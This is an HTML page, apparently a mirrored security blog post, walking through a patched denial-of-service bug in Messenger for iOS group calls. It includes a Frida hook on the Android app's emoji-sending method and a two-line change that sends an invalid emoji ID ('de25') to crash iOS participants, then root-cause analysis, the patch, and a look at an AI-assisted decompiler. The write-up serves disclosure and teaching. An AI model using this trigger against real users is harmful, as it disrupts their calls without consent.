@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Messenger Group Call DoS for iOS — Signal 11</title><style>
+*{box-sizing:border-box}body{margin:0;background:#050706;color:#e6e2d4;font-family:Helvetica,Arial,sans-serif}
+a{color:inherit;text-decoration:none}.top{position:relative;z-index:3;display:flex;justify-content:space-between;gap:24px;padding:24px 4vw;font-size:11px;letter-spacing:.2em;text-transform:uppercase}
+.brand{font-weight:800;letter-spacing:.4em}.brand b{color:#d99a2b}nav{display:flex;gap:20px;flex-wrap:wrap;color:#9aa39b}nav a:hover{color:#22c3aa}
+.hero{position:relative;min-height:62vh;overflow:hidden;border-bottom:1px solid #22302a}.hero svg{position:absolute;inset:0;width:100%;height:100%}
+.hero .in{position:relative;z-index:2;padding:9vh 4vw;max-width:820px}.kicker{font-size:11px;letter-spacing:.35em;color:#22c3aa;text-transform:uppercase}
+h1{font-family:Georgia,serif;font-weight:400;font-size:clamp(54px,9vw,124px);line-height:.92;margin:20px 0}h1 em{color:#d99a2b}
+.hero p{font-size:18px;line-height:1.65;color:#b9beb2;max-width:560px}.notice{font-size:11px;color:#7e887f}.notice a{text-decoration:underline}
+.survey{max-width:1240px;margin:auto;padding:56px 4vw 110px}.survey h2{font-size:11px;letter-spacing:.35em;text-transform:uppercase;color:#8b948c;display:flex;justify-content:space-between}
+.row{display:grid;grid-template-columns:34px 110px 1fr 130px 120px;align-items:center;gap:18px;padding:24px 10px;border-top:1px solid #1e2a25;transition:background .2s,padding-left .2s}
+.row:last-child{border-bottom:1px solid #1e2a25}.row:hover{background:#0b120f;padding-left:20px}
+.pin{width:13px;height:13px;border-radius:50%;background:var(--c);box-shadow:0 0 0 5px #050706,0 0 0 6px var(--c)}
+.elev{font-family:ui-monospace,Menlo,monospace;color:#d99a2b;font-size:18px}.elev small{color:#77817a;font-size:11px}
+.title{font-family:Georgia,serif;font-size:clamp(21px,3vw,32px);line-height:1.15}.date{color:#98a198;font-size:13px}.tag{justify-self:end;font-size:10px;letter-spacing:.24em;text-transform:uppercase;color:#22c3aa;border:1px solid #20554c;padding:6px 9px}
+footer{display:flex;justify-content:space-between;gap:20px;padding:24px 4vw;border-top:1px solid #1e2a25;font-size:11px;letter-spacing:.16em;text-transform:uppercase;color:#7e887f}
+.posthero{position:relative;overflow:hidden;border-bottom:1px solid #22302a}.posthero svg{position:absolute;inset:0;width:100%;height:100%;opacity:.75}
+.posthero .in{position:relative;padding:10vh 4vw 8vh;max-width:1100px;margin:auto}.posthero h1{font-size:clamp(42px,7vw,86px);max-width:900px}
+.meta{font-family:ui-monospace,Menlo,monospace;color:#d99a2b}.wrap{max-width:820px;margin:auto;padding:64px 24px 110px}
+article{font-family:Georgia,serif;font-size:18px;color:#d7dacd}article h2{font-size:32px;font-weight:400;color:#f0ead8;margin:2.1em 0 .7em}
+article h2:before{content:"⌖ ";color:#22c3aa;font-size:22px}article img,article video{margin:28px auto;border:1px solid #2a3a32;background:#0a0f0c;padding:10px}
+article pre{background:#0a100d;border:1px solid #22362d;color:#bfe3cf}article p code{color:#e8b34b}
+@media(max-width:760px){.row{grid-template-columns:26px 82px 1fr;gap:12px}.date,.tag{display:none}.top{display:block}nav{margin-top:14px}}
+
+article p{line-height:1.75;margin:0 0 1.15em}article h2{line-height:1.2}article img,article video{max-width:100%;height:auto;display:block}
+article pre{overflow:auto;padding:18px 20px;font:13px/1.65 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace}
+article code{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:.88em}
+article ol{line-height:1.7}article a{color:inherit}
+</style></head><body><header class="top"><a class="brand" href="index.html">SIGNAL <b>11</b></a><nav><a href="index.html">Posts</a><a href="../about.html">About</a><a href="../training.html">Training</a><a href="../tools.html">Tools</a><a href="../presentations.html">Presentations</a><a href="https://github.com/datalocaltmp">GitHub</a><a href="#">Twitter</a></nav></header>
+<main><section class="posthero"><svg viewBox="0 0 1200 560" preserveAspectRatio="xMidYMid slice" aria-hidden="true"><path d="M847,250 L839,251 L837,251 L843,254 L851,258 L856,264 L855,268 L848,269 L841,268 L835,266 L830,266 L825,267 L819,268 L814,267 L815,261 L822,254 L832,249 L840,247 L840,248 L828,250 L811,250 L795,247 L788,243 L789,239 L797,237 L805,237 L811,236 L814,234 L819,231 L824,231 L830,234 L833,240 L833,246 L831,249 L832,248 L839,245 L850,242 L860,242 L863,244 L858,248 Z" fill="none" stroke="#d99a2b" stroke-width="1.6" opacity="0.95"/><path d="M897,250 L891,255 L884,259 L878,263 L873,267 L867,270 L859,272 L851,272 L844,273 L837,274 L830,278 L820,284 L806,289 L790,292 L777,289 L770,282 L770,273 L777,264 L785,258 L790,253 L792,250 L791,247 L789,243 L789,239 L790,235 L792,230 L794,224 L798,217 L806,211 L817,207 L830,208 L841,212 L849,219 L853,226 L856,231 L863,232 L873,233 L885,235 L894,239 L899,244 Z" fill="none" stroke="#1f9e8f" stroke-width="0.8" opacity="0.89"/><path d="M893,250 L903,256 L915,265 L921,275 L914,283 L898,287 L880,287 L866,287 L855,291 L845,300 L830,311 L810,317 L790,316 L776,307 L769,295 L767,284 L762,276 L753,271 L741,265 L735,258 L739,250 L753,243 L769,239 L780,236 L780,231 L774,220 L770,206 L775,193 L791,185 L811,186 L830,191 L845,198 L859,202 L875,202 L894,203 L909,208 L916,216 L913,228 L902,238 L893,245 Z" fill="none" stroke="#6b5a2e" stroke-width="0.8" opacity="0.84"/><path d="M952,250 L946,260 L945,270 L947,282 L944,294 L934,305 L915,312 L891,314 L869,313 L848,312 L830,313 L811,315 L790,316 L770,313 L754,306 L744,296 L737,286 L728,278 L713,270 L696,261 L682,250 L678,237 L687,225 L705,216 L727,210 L746,205 L760,199 L774,191 L790,184 L809,180 L830,180 L849,185 L866,191 L882,195 L901,198 L923,201 L944,206 L959,215 L964,227 L960,239 Z" fill="none" stroke="#d99a2b" stroke-width="0.8" opacity="0.78"/><path d="M1020,250 L1020,266 L1008,281 L989,293 L968,304 L949,313 L930,323 L908,332 L883,337 L856,338 L830,334 L807,329 L784,325 L761,322 L736,319 L712,313 L693,303 L684,290 L682,276 L685,262 L684,250 L679,237 L672,223 L668,206 L675,190 L693,177 L719,168 L748,164 L777,163 L804,162 L830,162 L856,164 L879,170 L897,180 L911,191 L922,201 L936,209 L957,216 L982,224 L1006,235 Z" fill="none" stroke="#1f9e8f" stroke-width="1.6" opacity="0.73"/><path d="M1019,250 L1005,265 L996,279 L990,293 L981,309 L967,323 L945,334 L919,343 L890,349 L861,355 L830,360 L796,364 L762,362 L730,354 L707,341 L691,324 L680,308 L668,294 L652,281 L634,267 L620,250 L616,232 L626,215 L647,200 L672,189 L697,179 L720,170 L744,160 L770,152 L799,147 L830,147 L860,150 L888,154 L919,157 L952,161 L986,167 L1017,177 L1037,194 L1042,213 L1034,233 Z" fill="none" stroke="#6b5a2e" stroke-width="0.8" opacity="0.67"/><path d="M1057,250 L1070,270 L1071,292 L1058,312 L1034,329 L1002,342 L969,352 L936,361 L902,369 L867,375 L830,376 L793,373 L759,366 L727,358 L696,348 L665,338 L634,326 L609,310 L594,291 L592,270 L602,250 L616,232 L630,215 L641,199 L650,180 L664,161 L685,144 L716,130 L752,122 L791,118 L830,118 L869,120 L906,125 L941,134 L970,147 L991,164 L1004,183 L1013,200 L1025,216 L1040,232 Z" fill="none" stroke="#d99a2b" stroke-width="0.8" opacity="0.62"/><path d="M1107,250 L1111,274 L1098,296 L1070,315 L1036,330 L1004,343 L976,357 L949,374 L916,392 L876,405 L830,409 L784,404 L743,392 L707,378 L674,365 L640,351 L609,336 L585,316 L575,294 L578,271 L588,250 L597,230 L599,210 L598,187 L603,162 L621,138 L654,120 L697,111 L744,109 L788,109 L830,110 L872,109 L915,110 L957,117 L994,130 L1020,149 L1039,169 L1054,189 L1071,208 L1091,228 Z" fill="none" stroke="#1f9e8f" stroke-width="0.8" opacity="0.56"/><path d="M1118,250 L1134,276 L1141,304 L1133,332 L1104,356 L1061,373 L1013,384 L965,392 L921,399 L877,408 L830,414 L781,414 L735,405 L696,390 L663,373 L632,356 L598,340 L562,323 L529,302 L510,277 L508,250 L524,224 L548,201 L572,180 L593,158 L613,134 L641,111 L680,93 L728,83 L780,83 L830,88 L876,96 L920,103 L964,109 L1008,119 L1047,134 L1074,155 L1089,180 L1097,204 L1105,227 Z" fill="none" stroke="#6b5a2e" stroke-width="1.6" opacity="0.51"/><path d="M1182,250 L1175,279 L1159,307 L1139,334 L1116,361 L1086,386 L1045,408 L993,421 L936,425 L881,421 L830,415 L782,411 L733,409 L680,407 L626,400 L578,384 L542,362 L520,334 L508,306 L501,278 L494,250 L490,221 L496,192 L517,165 L551,142 L593,124 L637,108 L681,94 L725,78 L775,64 L830,57 L887,59 L939,72 L981,92 L1016,114 L1048,134 L1082,152 L1119,171 L1153,194 L1175,221 Z" fill="none" stroke="#d99a2b" stroke-width="0.8" opacity="0.45"/><path d="M1218,250 L1216,283 L1202,314 L1176,344 L1143,371 L1103,395 L1056,416 L1002,431 L945,439 L887,443 L830,442 L774,439 L717,435 L660,428 L605,415 L555,397 L516,372 L491,342 L477,311 L472,280 L471,250 L474,220 L481,190 L497,160 L524,131 L560,106 L604,84 L654,66 L709,52 L768,43 L830,40 L891,45 L947,58 L996,76 L1037,98 L1074,120 L1109,142 L1145,164 L1178,190 L1204,218 Z" fill="none" stroke="#1f9e8f" stroke-width="0.8" opacity="0.40"/><path d="M236,430 L234,432 L227,433 L218,432 L211,430 L210,430 L214,433 L218,438 L219,444 L215,448 L210,448 L205,446 L202,442 L200,441 L196,440 L191,440 L186,439 L186,436 L193,433 L202,431 L210,430 L211,430 L206,429 L197,426 L190,422 L189,419 L194,418 L200,420 L205,422 L208,422 L210,420 L214,417 L220,414 L225,415 L227,418 L225,422 L222,425 L221,427 L225,427 L231,428 Z" fill="none" stroke="#d99a2b" stroke-width="1.6" opacity="0.95"/><path d="M262,430 L263,434 L262,439 L262,444 L259,449 L252,453 L243,454 L233,454 L223,451 L216,449 L210,447 L204,449 L197,451 L188,453 L179,453 L172,450 L168,446 L167,442 L167,437 L166,434 L164,430 L163,426 L164,422 L168,419 L173,416 L178,413 L182,410 L186,405 L192,401 L201,398 L210,398 L218,401 L224,407 L227,412 L229,416 L232,418 L238,419 L246,420 L253,422 L259,426 Z" fill="none" stroke="#1f9e8f" stroke-width="0.8" opacity="0.89"/><path d="M289,430 L294,437 L298,445 L295,453 L284,459 L269,461 L253,461 L240,461 L230,463 L221,467 L210,471 L197,472 L186,469 L179,463 L176,455 L173,450 L166,447 L153,445 L137,443 L124,437 L117,430 L119,422 L126,416 L134,409 L141,403 L147,396 L156,390 L169,387 L185,388 L199,394 L210,401 L217,406 L224,407 L234,404 L249,401 L265,401 L278,404 L284,410 L285,417 L286,424 Z" fill="none" stroke="#6b5a2e" stroke-width="0.8" opacity="0.84"/><path d="M319,430 L308,438 L297,445 L291,452 L290,461 L289,472 L282,483 L267,490 L248,492 L227,488 L210,482 L196,478 L181,477 L165,477 L149,475 L136,470 L129,461 L129,452 L129,444 L124,437 L113,430 L101,421 L93,410 L97,399 L111,392 L132,388 L152,387 L167,385 L180,381 L194,375 L210,371 L228,370 L243,375 L255,383 L263,391 L272,397 L285,401 L302,405 L316,412 L322,421 Z" fill="none" stroke="#d99a2b" stroke-width="0.8" opacity="0.78"/><path d="M366,430 L367,443 L357,456 L339,465 L316,471 L295,475 L276,479 L260,483 L245,487 L228,491 L210,493 L191,494 L171,494 L150,493 L128,490 L105,486 L86,478 L73,467 L70,454 L75,441 L83,430 L91,420 L96,410 L99,400 L104,389 L114,379 L129,371 L149,366 L170,364 L190,363 L210,363 L230,364 L249,366 L267,370 L283,376 L297,384 L310,391 L324,399 L340,407 L356,418 Z" fill="none" stroke="#1f9e8f" stroke-width="1.6" opacity="0.73"/><path d="M368,430 L359,443 L349,454 L339,465 L330,476 L319,488 L304,499 L285,508 L261,514 L236,517 L210,516 L185,514 L160,511 L136,507 L113,501 L93,493 L77,482 L66,469 L60,456 L55,443 L52,430 L51,417 L55,403 L65,391 L82,380 L102,372 L123,366 L143,360 L164,354 L186,348 L210,344 L236,342 L262,344 L287,350 L308,358 L327,367 L344,378 L358,390 L368,403 L371,416 Z" fill="none" stroke="#6b5a2e" stroke-width="0.8" opacity="0.67"/><path d="M1107,520 L1099,522 L1094,522 L1092,523 L1093,525 L1092,526 L1088,526 L1084,524 L1081,521 L1080,520 L1080,522 L1078,527 L1072,533 L1064,537 L1058,536 L1057,532 L1062,527 L1069,523 L1073,521 L1072,521 L1067,520 L1061,518 L1060,517 L1063,515 L1068,515 L1072,516 L1073,515 L1072,512 L1073,508 L1076,506 L1080,507 L1082,512 L1082,517 L1080,520 L1080,520 L1086,517 L1096,514 L1107,513 L1114,514 L1113,517 Z" fill="none" stroke="#d99a2b" stroke-width="1.6" opacity="0.95"/><path d="M1119,520 L1129,524 L1137,530 L1138,536 L1129,539 L1114,538 L1099,534 L1090,531 L1086,530 L1084,533 L1080,538 L1073,542 L1067,542 L1062,539 L1059,535 L1056,533 L1048,532 L1036,532 L1023,530 L1016,525 L1019,520 L1031,516 L1046,514 L1056,513 L1058,512 L1056,507 L1054,501 L1057,496 L1065,495 L1073,498 L1080,503 L1084,506 L1088,506 L1096,504 L1106,501 L1116,501 L1120,504 L1119,509 L1115,514 L1114,517 Z" fill="none" stroke="#1f9e8f" stroke-width="0.8" opacity="0.89"/><path d="M1134,520 L1126,524 L1122,527 L1123,532 L1127,538 L1129,546 L1125,553 L1115,557 L1102,557 L1090,555 L1080,554 L1070,554 L1058,556 L1044,557 L1031,556 L1023,550 L1021,543 L1022,536 L1024,530 L1024,525 L1020,520 L1017,515 L1019,509 L1026,505 L1037,503 L1046,502 L1052,500 L1056,495 L1060,487 L1068,479 L1080,473 L1094,473 L1106,477 L1115,484 L1121,490 L1128,495 L1135,499 L1142,503 L1145,509 L1142,515 Z" fill="none" stroke="#6b5a2e" stroke-width="0.8" opacity="0.84"/><path d="M1151,520 L1150,526 L1153,533 L1156,541 L1154,549 L1145,555 L1132,558 L1119,561 L1107,564 L1095,569 L1080,575 L1063,578 L1045,577 L1031,571 L1023,562 L1020,552 L1018,544 L1011,539 L1001,534 L991,528 L986,520 L989,512 L998,506 L1009,501 L1018,496 L1023,490 L1028,482 L1036,473 L1048,468 L1064,467 L1080,469 L1094,473 L1107,476 L1121,477 L1138,477 L1155,480 L1167,486 L1171,495 L1166,505 L1157,513 Z" fill="none" stroke="#d99a2b" stroke-width="0.8" opacity="0.78"/><path d="M1196,520 L1202,530 L1199,541 L1188,549 L1172,555 L1156,560 L1143,566 L1132,574 L1118,583 L1101,591 L1080,593 L1059,590 L1042,583 L1028,574 L1017,566 L1006,560 L994,554 L983,546 L978,538 L979,529 L984,520 L987,512 L985,504 L980,493 L977,480 L981,467 L995,458 L1016,453 L1040,454 L1061,457 L1080,461 L1097,462 L1115,463 L1132,465 L1147,471 L1157,479 L1163,488 L1168,496 L1175,504 L1185,511 Z" fill="none" stroke="#1f9e8f" stroke-width="1.6" opacity="0.73"/></svg><div class="in"><div class="kicker">Benchmark ⌖ 1,240 m · reversing</div>
+<h1>Messenger Group Call DoS for iOS</h1><p class="meta">Luke McLaren · Dec 11, 2024 · redesign concept / mirror · canonical s11research.com</p></div></section>
+<div class="wrap"><article><p>Messenger is used by hundreds of millions of people globally, and as of December 2023, it has adopted end-to-end encryption (E2EE) by default for chats and calls. However, when a group chat is created, it initially does not use E2EE. Interestingly, non-E2EE groups have access to certain features that are unavailable in their E2EE counterparts. One such feature, highlighted in this write-up, is the ability to send emoji reactions within group calls.</p><p>This write-up aims to illustrate the process of discovering a denial-of-service (DoS) bug that affects Messenger for iOS. The bug was originally identified in version 472.0.0, while the analysis was conducted on version 477.0.0 using an archived copy of the Messenger .ipa file installed via TrollStore. This issue has since been patched and is not present in the latest version of Messenger for iOS. However, installing older versions of Messenger can allow you to reproduce the bug.</p><h2 id="group-call-emoji-reactions">Group Call Emoji Reactions</h2><p>The ability to send emoji reactions in group calls is demonstrated in the GIF below. As shown, users can add a reaction to the video stream, which is displayed to the recipient in the top right corner.</p><p><a href="https://s11research.com/assets/media/emoji_example.gif"><img alt="emoji example" loading="lazy" src="https://s11research.com/assets/media/emoji_example.gif"/></a></p><p>A question we might ask ourselves is, <em>“How are these emojis transferred to the recipient’s device?”</em>. Through reverse engineering the Messenger APK with JADX and performing dynamic analysis with Frida (a detailed explanation of that process is beyond the scope of this write-up), it was discovered that two classes are responsible for sending emoji reactions:</p><pre><code>    com.facebook.rsys.reactions.gen.SendEmojiInputModel
+    com.facebook.rsys.reactions.gen.ReactionsApi$CProxy
+</code></pre><p>More specifically, the <code>ReactionApi$CProxy</code> class contains the <code>sendEmoji(SendEmojiInputModel emoji)</code> method, which is used to send an instance of the <code>SendEmojiInputModel</code> class. Using Frida, we can intercept calls to this function and extract the value of the emoji. The script to accomplish this is as follows:</p><pre><code>import frida
+import sys
+
+&#x27;&#x27;&#x27;
+ * Requires an Android device running frida-server - Create a non-encrypted group call.
+ * React in the call with any emoji
+ * Note: Replace &#x27;emulator-5554&#x27; with device serial number if not using emulator
+&#x27;&#x27;&#x27;
+
+FRIDA_SCRIPT = &quot;&quot;&quot;
+    var classFactory;
+    const classLoaders = Java.enumerateClassLoadersSync();
+    let SendEmojiInputModel = null;
+    let CProxy = null;
+    var CProxyInstance = null;
+
+	// Search all class loaders for SendEmojiInputModel and
+	// ReactionsApi$CProxy classes
+    for (const classLoader in classLoaders) {
+        try {
+            classLoaders[classLoader].findClass(&quot;com.facebook.rsys.reactions.gen.SendEmojiInputModel&quot;);
+            classLoaders[classLoader].findClass(&quot;com.facebook.rsys.reactions.gen.ReactionsApi$CProxy&quot;);
+
+            classFactory = Java.ClassFactory.get(classLoaders[classLoader]);
+            
+            SendEmojiInputModel = classFactory.use(&quot;com.facebook.rsys.reactions.gen.SendEmojiInputModel&quot;);
+            CProxy = classFactory.use(&quot;com.facebook.rsys.reactions.gen.ReactionsApi$CProxy&quot;);
+            
+            console.log(&#x27;[+] Found SendEmojiInputModel Class - continue to send Emoji reaction.&#x27;);
+            break;
+        } catch (e) {
+            // console.log( e);
+            continue;
+        }
+    }
+
+    CProxy[&quot;sendEmoji&quot;].implementation = function (emoji) {
+		console.log(&#x27;[+] Sending emoji reaction with value: &#x27; + emoji.emojiId.value);
+		this[&quot;sendEmoji&quot;](emoji);
+    };
+&quot;&quot;&quot;
+
+#replace 9B071FFAZ008YV with device id running frida
+session = frida.get_device(&quot;emulator-5554&quot;).attach(&quot;Messenger&quot;)
+script = session.create_script(FRIDA_SCRIPT)
+
+def on_message(message, data):
+    if(&#x27;payload&#x27; in message):
+        print(message[&#x27;payload&#x27;])
+    else:
+        print(message)
+
+script.on(&#x27;message&#x27;, on_message)
+script.load()
+sys.stdin.read()</code></pre><p>When we execute this script, we discover that the data being sent to the recipient is a string containing a hexadecimal representation of the emoji.</p><pre><code>(env) dev@Mac-mini emoji % python3 emoji_poc.py
+[+] Found SendEmojiInputModel Class - continue to send Emoji reaction.
+[+] Sending emoji reaction with value: &#x27;1f621&#x27;</code></pre><p><a href="https://s11research.com/assets/media/unicode.png"><img alt="unicode representation" loading="lazy" src="https://s11research.com/assets/media/unicode.png"/></a></p><h2 id="invalid-reactions-dos-bug">Invalid Reactions - DoS Bug</h2><p>Next, we should ask ourselves, <em>“What happens when we send a string that does not represent an emoji?”</em>. To explore this, we modify the Frida script to change the string to a value that does not correspond to any valid emoji—such as <code>de25</code>, or as shown in the video below, <code>F_fe0fACE_WITH_COLON_THREE</code>.</p><p>Note that the true explanation of what this string represents is slightly more nuanced. It is a value defined in Meta’s “EmoticonsList” and has been enumerated <a href="https://github.com/Crissov/unicode-proposals/issues/254">here</a>. However, for simplicity, it can be thought of as a hexadecimal representation of a Unicode character.</p><p>Adding the following lines above the <code>this["sendEmoji"](emoji)</code> call in the previously shown script replaces the emoji with an invalid input:</p><pre><code>var payload = &#x27;de25&#x27;;
+emoji.emojiId.value = payload;</code></pre><p>Using this new script to adjust the input, we send an emoji reaction in a group call and observe its effects on the iOS participant.</p><p> <video controls=""> <source src="https://s11research.com/assets/media/trigger.webm" type="video/webm"/> Your browser does not support the video tag. Here is a <a href="https://s11research.com/assets/media/trigger.webm">link to the video file</a> instead. </video></p><p>In the video, we see that the iOS participant’s Messenger app crashes. Using the console provided by Xcode, we observe the following log statement.</p><pre><code>*** Terminating app due to uncaught exception &#x27;NSInvalidArgumentException&#x27;, reason: &#x27;-[__NSCFString appendString:]: nil argument&#x27;
+
+*** First throw call stack:
+
+(0x180d07d0c 0x1984f8ee4 0x180e026a8 0x180da4374 0x180c90eb8 0x11cfcd628 0x103cd8c34 0x11d03de54 0x11c191b08 0x11b91b428 0x11b935708 0x11b93e6a4 0x11b93e5e4 0x180cb2988 0x180ce61a8 0x11b93dd6c 0x11b91c4b0 0x11b920e18 0x11b920de8 0x1026f2910 0x1026f28c4 0x1823f5cc8 0x180cb382c 0x180c84a64 0x180c7fec4 0x180c93240 0x1a1763988 0x18349341c 0x18322cb88 0x102248590 0x1024743d0)</code></pre><p>While this bug does not provide any remote memory corruption primitives that could enable RCE, it does cause a denial of service (DoS) for all iOS group call attendees. Note that while the sending Android device also crashes, this issue is limited to the sending device and does not affect any Android recipients. Next, let’s examine the stack trace and identify the root cause of the bug.</p><h2 id="root-cause-analysis">Root Cause Analysis</h2><p>The stack trace included in the exception is our first point of investigation for root cause analysis. Initially, the stack trace does not include the module associated with the address. Using Frida, we can enumerate all modules loaded into the Messenger process and map these addresses ourselves. It’s important to perform this step before triggering the bug, as Address Space Layout Randomization (ASLR) shifts the base addresses.</p><ol><li>First, enumerate all the modules and save them to disk using the following:</li></ol><pre><code># python3 ./enumerate.py &gt; modules.json
+import frida
+import sys
+
+FRIDA_SCRIPT = &quot;&quot;&quot;
+    send(Process.enumerateModules());
+&quot;&quot;&quot;
+
+session = frida.get_device(&quot;&lt;iOS UUID&gt;&quot;).attach(&quot;Messenger&quot;)
+script = session.create_script(FRIDA_SCRIPT)
+
+def on_message(message, data):
+    if(&#x27;payload&#x27; in message):
+        print(message[&#x27;payload&#x27;])
+    else:
+        print(message)
+
+script.on(&#x27;message&#x27;, on_message)
+script.load()
+sys.stdin.read()</code></pre><ol><li>Then, execute the following script, which includes our stack trace:</li></ol><pre><code># python3 ./find.py
+import json
+
+trace = [0x181f5fd0c,0x199750ee4,0x18205a6a8,0x181ffc374,0x181ee8eb8,0x11a8c5628,0x10424cc34,0x11a935e54,0x119a89b08,0x119213428,0x11922d708,0x1192366a4,0x1192365e4,0x181f0a988,0x181f3e1a8,0x119235d6c,0x1192144b0,0x119218e18,0x119218de8,0x102c66910,0x102c668c4,0x18364dcc8,0x181f0b82c,0x181edca64,0x181ed7ec4,0x181eeb240,0x1a29bb988,0x1846eb41c,0x184484b88,0x10275c590,0x102ac03d0]
+
+# Open and read the JSON file
+with open(&#x27;modules.json&#x27;, &#x27;r&#x27;) as file:
+    modules = json.load(file)
+
+for i, address in enumerate(trace):
+    for module in modules:
+        module_base = int(module[&#x27;base&#x27;], base=16)
+        module_end = module_base + int(module[&#x27;size&#x27;])
+        if address &gt;= module_base and address &lt;= module_end:
+            print(&#x27;[&#x27;+str(i)+&#x27;] address: &#x27; + hex(address) + &#x27; module: &#x27;+ module[&#x27;name&#x27;] +&#x27; base: &#x27; + module[&#x27;base&#x27;])</code></pre><ol><li>Finally, we have a stack trace that associates the addresses with the various frameworks and libraries from the process.</li></ol><pre><code>[0] address: 0x181f5fd0c module: CoreFoundation base: 0x181ecd000
+[1] address: 0x199750ee4 module: libobjc.A.dylib base: 0x19973c000
+[2] address: 0x18205a6a8 module: CoreFoundation base: 0x181ecd000
+[3] address: 0x181ffc374 module: CoreFoundation base: 0x181ecd000
+[4] address: 0x181ee8eb8 module: CoreFoundation base: 0x181ecd000
+
+//Notable as the last call to a Messenger framework and associated with RTC functionality.
+[5] address: 0x11a8c5628 module: RTCAndSpark base: 0x118f30000
+
+[6] address: 0x10424cc34 module: LightSpeedCore base: 0x102b4c000
+[7] address: 0x11a935e54 module: RTCAndSpark base: 0x118f30000
+[8] address: 0x119a89b08 module: RTCAndSpark base: 0x118f30000
+[9] address: 0x119213428 module: RTCAndSpark base: 0x118f30000
+[10] address: 0x11922d708 module: RTCAndSpark base: 0x118f30000
+[11] address: 0x1192366a4 module: RTCAndSpark base: 0x118f30000
+[12] address: 0x1192365e4 module: RTCAndSpark base: 0x118f30000
+[13] address: 0x181f0a988 module: CoreFoundation base: 0x181ecd000
+[14] address: 0x181f3e1a8 module: CoreFoundation base: 0x181ecd000
+[15] address: 0x119235d6c module: RTCAndSpark base: 0x118f30000
+[16] address: 0x1192144b0 module: RTCAndSpark base: 0x118f30000
+[17] address: 0x119218e18 module: RTCAndSpark base: 0x118f30000
+[18] address: 0x119218de8 module: RTCAndSpark base: 0x118f30000
+[19] address: 0x102c66910 module: LightSpeedCore base: 0x102b4c000
+[20] address: 0x102c668c4 module: LightSpeedCore base: 0x102b4c000
+[21] address: 0x18364dcc8 module: Foundation base: 0x1835e1000
+[22] address: 0x181f0b82c module: CoreFoundation base: 0x181ecd000
+[23] address: 0x181edca64 module: CoreFoundation base: 0x181ecd000
+[24] address: 0x181ed7ec4 module: CoreFoundation base: 0x181ecd000
+[25] address: 0x181eeb240 module: CoreFoundation base: 0x181ecd000
+[26] address: 0x1a29bb988 module: GraphicsServices base: 0x1a29ba000
+[27] address: 0x1846eb41c module: UIKitCore base: 0x184206000
+[28] address: 0x184484b88 module: UIKitCore base: 0x184206000
+[29] address: 0x10275c590 module: Messenger base: 0x102758000
+[30] address: 0x102ac03d0 module: dyld base: 0x102aa8000</code></pre><p>Let’s examine the last call to a Messenger framework, which is #5 in the stack trace. Using the base address and some arithmetic, we determine that we should investigate offset <code>0x1995628</code> within the <code>RTCAndSpark</code> binary. To obtain this binary, we follow the process documented <a href="https://s11research.com/posts/iOS-App-Extraction/">here</a> to extract the Messenger .ipa file and load it into Ghidra using batch mode.</p><p>Once Ghidra processes the nested files, we decompile and analyze the <code>RTCAndSpark</code> binary. Knowing that <code>0x1995628</code> was the next instruction to execute before the crash, we observe that the previous instruction made a call to <code>appendString</code>, identifying it as the location of the bug.</p><p><a href="https://s11research.com/assets/media/bug_location.png"><img alt="bug location" loading="lazy" src="https://s11research.com/assets/media/bug_location.png"/></a></p><p>It appears the issue stems from a lack of validation to ensure that the input passed to <code>appendString</code> is not null. The input value is associated with a call to <code>strtol</code>, which converts the original emoji hex string into a long.</p><p>Upon reviewing the <code>RTCAndSpark</code> binary after the bug was reported and patched, we observe that the return value from <code>strtol</code> is now validated, and the <code>appendString</code> call is only executed if the value is non-zero. This update effectively resolves the DoS bug in Messenger for iOS by allowing invalid reactions to be silently handled.</p><p><a href="https://s11research.com/assets/media/patch_location.png"><img alt="patch location" loading="lazy" src="https://s11research.com/assets/media/patch_location.png"/></a></p><h2 id="malimite-gpt-powered-analysis">Malimite - GPT Powered Analysis</h2><p>At the 7th edition of <em>Objective by the Sea</em>, a conference dedicated to macOS and iOS security, Laurie Wired introduced a new iOS decompilation tool called Malimite (available <a href="https://github.com/LaurieWired/Malimite">here</a>).</p><p><a href="https://s11research.com/assets/media/malimite.png"><img alt="malimite" loading="lazy" src="https://s11research.com/assets/media/malimite.png"/></a></p><p>Among its many features, one that particularly stood out to me was its ability to interface with GPT to improve the legibility of Ghidra’s decompiled Objective-C code. Always looking for ways to incorporate AI into my workflow, I saw this iOS-specific bug as a perfect opportunity to put the tool through its paces.</p><p>I first loaded the vulnerable version of Messenger and was greeted by the <code>info.plist</code> file, which contained all the entitlements and various other properties.</p><p><a href="https://s11research.com/assets/media/plist.png"><img alt="plist" loading="lazy" src="https://s11research.com/assets/media/plist.png"/></a></p><p>I could also then easily navigate to and review the <code>info.plist</code> associated with the <code>RTCAndSpark</code> framework, the framework containing the vulnerable function.</p><p><a href="https://s11research.com/assets/media/initial.png"><img alt="initial" loading="lazy" src="https://s11research.com/assets/media/initial.png"/></a></p><p>Using the <code>Classes</code> menu, I selected an obfuscated function that I thought was sufficiently complex and written in Objective-C. With the Function Assist feature, I was able to send the Ghidra output to GPT-4 (using a built-in prompt defined in Malimite), which resulted in the following:</p><p><a href="https://s11research.com/assets/media/first_analysis.png"><img alt="first analysis" loading="lazy" src="https://s11research.com/assets/media/first_analysis.png"/></a></p><p>The GPT-4 analysis worked quite well in making the code more legible, properly constructing allocations for both <code>NSMutableDictionary</code> and <code>FileUploadAttachment</code>. Unfortunately, the calls to <code>_objc_msgSend(...)</code> are wrapped in Messenger, which hindered the analysis.</p><p><a href="https://s11research.com/assets/media/wrapper.png"><img alt="wrapper" loading="lazy" src="https://s11research.com/assets/media/wrapper.png"/></a></p><p>Fortunately, you can edit the function to collapse these wrappers before sending it off to GPT-4, which improved the analysis results. Although I couldn’t find the obfuscated vulnerable functions within <code>RTCAndSpark</code> directly within Malimite, I was able to replace the contents of a donor function with the Ghidra output and send that off to GPT-4 for analysis.</p><p><a href="https://s11research.com/assets/media/bug_analysis.png"><img alt="bug analysis" loading="lazy" src="https://s11research.com/assets/media/bug_analysis.png"/></a></p><p>I was pleased with the GPT-4 output given the patched code. It clearly illustrated that there was a string being constructed from the emoji’s hex representation and that the call to <code>appendString</code> only occurred after the output of <code>strtol</code> had been validated.</p><p>All in all, I believe this tool represents an excellent starting point for something akin to JADX, as it’s purpose-built for analyzing .ipa files. The integration of GPT from the outset will set the tone for the project, and I look forward to seeing how it evolves within the community.</p></article></div></main><footer><span>v18 — topographic 